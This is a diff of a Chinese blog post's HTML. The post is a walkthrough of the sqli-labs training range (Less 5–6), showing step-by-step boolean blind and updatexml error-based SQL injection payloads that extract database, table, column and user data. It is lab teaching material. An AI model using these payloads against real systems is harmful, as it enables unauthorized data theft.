@@ -103,7 +103,7 @@
         <span class="post-meta-item-icon">
             <i class="ri-book-open-line"></i>
             <span class="post-meta-item-text"> 阅读时长≈</span>
-            <span class="post-count">14 分钟</span>
+            <span class="post-count">15 分钟</span>
         </span>
     </span>
 </div>
@@ -211,7 +211,7 @@
 <h2 id="三、正式按顺序问数据库"><a href="#三、正式按顺序问数据库" class="headerlink" title="三、正式按顺序问数据库"></a>三、正式按顺序问数据库</h2><p>&emsp;&emsp;盲注的顺序和联合查询完全一致：<strong>库名 → 表名 → 列名 → 数据</strong>，只是每一条都要拆成”长度 + 逐字符”两步。下面把关键语句列出来，实际测试时可以编写脚本快速测试。</p>
 <h3 id="第一步：当前库名"><a href="#第一步：当前库名" class="headerlink" title="第一步：当前库名"></a>第一步：当前库名</h3><p>&emsp;&emsp;数据库长度前面已经求出等于8，现在只需一个个求字符即可。</p>
 <p>&emsp;&emsp;<strong>求字符：</strong><code>?id=1&#39; and ascii(substr(database(),1,1))&gt;100 -- aaa</code></p>
-<p>&emsp;&emsp;最终结果拼出来是 <code>security</code>。</p>
+<p>&emsp;&emsp;最终结果拼出来是 <code>security</code>。<br>&emsp;</p>
 <h3 id="第二步：表名"><a href="#第二步：表名" class="headerlink" title="第二步：表名"></a>第二步：表名</h3><p>&emsp;&emsp;盲注没有回显位，所以表名不能像第一关那样一次列出来，只能用子查询 + <code>limit</code> 方法一行一行问。 这里数据库名可以写 <code>=database()</code>， <code>length</code> 在 <code>select</code> 后 。<strong>&#x26a0; 注意: 子查询要加括号，让 <code>and</code> 后面是一个可以比较的标量</strong>：</p>
 <ul>
 <li><strong>第一个表的长度：</strong><code>?id=1&#39; and (select length(table_name) from information_schema.tables where table_schema=database() limit 0,1)=6 -- aaa</code></li>
@@ -220,11 +220,18 @@
 <ul>
 <li><strong>第一个表的首字符：</strong><code>?id=1&#39; and ascii(substr((select table_name from information_schema.tables where table_schema=database() limit 0,1),1,1))=101 -- aaa</code></li>
 </ul>
-<p>&emsp;&emsp;<code>limit 0,1</code> 表示取第一行，改成 <code>limit 1,1</code> 就是第二行。</p>
-<h3 id="第三步：列名"><a href="#第三步：列名" class="headerlink" title="第三步：列名"></a>第三步：列名</h3><p><code>?id=1&#39; and (select length(column_name) from information_schema.columns where table_schema=database() and table_name=&#39;users&#39; limit 0,1)=2 -- aaa</code></p>
+<p>&emsp;&emsp;<code>limit 0,1</code> 表示取第一行，改成 <code>limit 1,1</code> 就是第二行。<br>&emsp;</p>
+<h3 id="第三步：列名"><a href="#第三步：列名" class="headerlink" title="第三步：列名"></a>第三步：列名</h3><ul>
+<li><strong>判断第一列的长度：</strong><code>?id=1&#39; and (select length(column_name) from information_schema.columns where table_schema=database() and table_name=&#39;users&#39; limit 0,1)=2 -- aaa</code></li>
+</ul>
 <p>&emsp;&emsp;第一个列的长度确认是 2（<code>id</code>），<code>limit 1,1</code> 可拿到第二列 <code>username</code>，长度 8。</p>
-<p>&emsp;&emsp;接下来再仿照前面，使用 <code>ascii</code> + <code>substr</code> + <code>limit</code> 方法查询列名的每一个字符。</p>
-<h3 id="第四步：数据"><a href="#第四步：数据" class="headerlink" title="第四步：数据"></a>第四步：数据</h3><p><code>?id=1&#39; and (select length(username) from users limit 0,1)=4 -- aaa</code></p>
+<ul>
+<li><strong>判断列名的第一个字符：</strong><code>?id=1&#39; and ascii(substr((select column_name from information_schema.columns where table_schema=&#39;security&#39; and table_name=&#39;users&#39; limit 0,1),1,1))=105 -- aaa</code><br>&emsp;</li>
+</ul>
+<h3 id="第四步：数据"><a href="#第四步：数据" class="headerlink" title="第四步：数据"></a>第四步：数据</h3><ul>
+<li><strong>判断第一个数据的长度：</strong><code>?id=1&#39; and (select length(username) from users limit 0,1)=4 -- aaa</code><br>&emsp;</li>
+<li><strong>判断第一个数据的字符：</strong><code>?id=1&#39; and ascii(substr((select username from users limit 0,1),1,1))=68 -- aaa</code></li>
+</ul>
 <p>&emsp;&emsp;回显正常，说明第一条用户名的长度是 4，接下来再仿照前面，使用 ascii + substr + limit 的方法查询列名的每一个字符。 (<code>Dumb</code>)（和前几关看到的回显对得上，可以互相印证）。</p>
 <h2 id="四、另一条路：报错注入"><a href="#四、另一条路：报错注入" class="headerlink" title="四、另一条路：报错注入"></a>四、另一条路：报错注入</h2><p>&emsp;&emsp;Less 5 后端源码的 else 分支是 <code>print_r(mysql_error())</code>，这意味着<strong>数据库的报错信息会原样打印到页面上</strong>。既然如此，我们可以故意构造一条语法错误，把想查的数据”夹带”在报错信息里带出来——这就是报错注入。</p>
 <p>&emsp;&emsp;常用的两个函数是 <code>updatexml()</code> 和 <code>extractvalue()</code>，它们的第二个参数要求是合法的 XPath 表达式，我们塞一个 <code>~（即0x7e）</code> 进去，数据库就会报错并把整段字符串回显出来：</p>
@@ -246,9 +253,9 @@
 </ul>
 <p>&emsp;&emsp;一真一假，说明是双引号字符型。只需把第五关的所有语句里用于闭合的 <code>&#39;</code> 换成 <code>&quot;</code> 就行，思路、步骤一个字都不用改：</p>
 <ul>
-<li>判断长度：<code>?id=1&quot; and length(database())=8 -- aaa</code></li>
-<li>字符：<code>?id=1&quot; and ascii(substr(database(),1,1))&gt;100 -- aaa</code></li>
-<li>报错注入：<code>?id=1&quot; and updatexml(1,concat(0x7e,(select database()),0x7e),1) -- aaa</code></li>
+<li><strong>判断长度：</strong><code>?id=1&quot; and length(database())=8 -- aaa</code></li>
+<li><strong>字符：</strong><code>?id=1&quot; and ascii(substr(database(),1,1))&gt;100 -- aaa</code></li>
+<li><strong>报错注入：</strong><code>?id=1&quot; and updatexml(1,concat(0x7e,(select database()),0x7e),1) -- aaa</code></li>
 </ul>
 <p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/6.png" alt="?id&#x3D;1&quot; and length(database())&#x3D;8 -- aaa"></p>
 <hr>
@@ -398,6 +405,15 @@
   
     
   <nav class="article-nav">
+    
+      <a href="/2026/12/06/sqli-labs%E9%9D%B6%E5%9C%BA-Less8-14/" class="article-nav-link">
+        <strong class="article-nav-caption">上一篇</strong>
+        <div class="article-nav-title">
+          
+            sqli-labs靶场 Less 8-14
+          
+        </div>
+      </a>
     
     
       <a href="/2026/12/04/sqli-labs%E9%9D%B6%E5%9C%BA-Less1-4/" class="article-nav-link">
